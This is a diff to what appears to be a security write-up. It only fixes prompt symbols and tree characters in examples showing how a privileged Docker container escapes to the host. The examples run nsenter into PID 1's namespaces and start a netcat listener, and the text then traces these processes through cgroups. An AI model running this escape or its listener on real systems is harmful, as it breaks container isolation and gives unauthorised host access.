@@ -16,23 +16,23 @@ spawn a shell with the host's namespaces, and created a `netcat` listener to hav
 # start up a new privileged container to allow the namespace escape
 $ docker run --privileged --pid=host --userns=host --rm -it ubuntu
 # the container is able to view the host processes
-root@feea595a3c86:/$ ps aux
+root@feea595a3c86:/# ps aux
 USER    PID %CPU    %MEM    VSZ     RSS     TTY STAT    START   TIME    COMMAND
 root    1   0.0     0.1     22696   13972   ?   Ss      Jun22   0:08    /sbin/init
 root    2   0.0     0.0     0       0       ?   S       Jun22   0:08    [kthreadd]
 root    3   0.0     0.0     0       0       ?   S       Jun22   0:08    [pool_workqueue_release]
 ...<snip>...
 # the container sees its own "docker-$CONTAINER_ID" cgroup as root
-root@feea595a3c86:/$ cat /proc/self/cgroup
+root@feea595a3c86:/# cat /proc/self/cgroup
 0::/
 # create a new bash process to use the host's namespaces and escape the container
-root@feea595a3c86:/$ nsenter --target 1 --mount --uts --ipc --net --pid -- bash -l
+root@feea595a3c86:/# nsenter --target 1 --mount --uts --ipc --net --pid -- bash -l
 # in the escaped shell, look at the init process's cgroup - note the use of "../../"
 # to indicate we're a higher level than the docker cgroup
-root@HOSTNAME:/$ cat /proc/1/cgroup
+root@HOSTNAME:/# cat /proc/1/cgroup
 0::/../../init.scope
 # spawn a netcat listener as a long-running process
-root@HOSTNAME:/$ nc -nvlp 8080
+root@HOSTNAME:/# nc -nvlp 8080
 Listening on 0.0.0.0 8080
 ```
 
@@ -47,10 +47,10 @@ From another terminal, we can review host the namespaces for each of these proce
 # view system cgroups to group all the container's processes
 $ sudo systemd-cgls -u docker-feea595a3c86.scope --no-pager
 Unit docker-feea595a3c86.scope (/system.slice/docker-feea595a3c86.scope):
-|--45467 /bin/bash
-|--45566 nsenter -t 1 --mount --uts --ipc --net --pid -- bash -l
-|--45567 bash -l
-|--45663 nc -nvlp 8080
+├─45467 /bin/bash
+├─45566 nsenter -t 1 --mount --uts --ipc --net --pid -- bash -l
+├─45567 bash -l
+└─45663 nc -nvlp 8080
 # verify the base shell spawned by our "docker run" command is only associated with the docker container
 $ sudo cat /proc/45567/cgroup
 0::/system.slice/docker-feea595a3c86.scope
